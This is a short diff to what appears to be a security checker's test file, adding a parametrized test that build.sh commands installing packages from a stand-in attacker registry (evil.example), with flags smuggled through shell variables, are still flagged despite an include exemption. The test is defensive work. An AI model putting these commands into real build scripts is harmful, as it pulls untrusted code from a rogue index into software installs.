@@ -75,3 +75,14 @@ def test_the_time_limit_still_propagates(monkeypatch):
     monkeypatch.setattr(package_sources._Reader, "shell", late)
     with pytest.raises(TimeLimit):
         _040({"build.sh": "echo hi\n"})
+
+
+@pytest.mark.parametrize("command", [
+    "$TOOL -I${x} --index-url=https://evil.example/simple pkg",
+    "$TOOL -I${x} --registry https://evil.example/ pkg",
+    "$TOOL -I${x} -i https://evil.example/simple pkg",
+    '"$PIP" install -I${x} --index-url https://evil.example/simple pkg',
+    "$T -F${x} https://evil.example/",
+])
+def test_the_include_exemption_is_for_that_word_only(command):
+    assert _040({"build.sh": command + "\n"}) != []
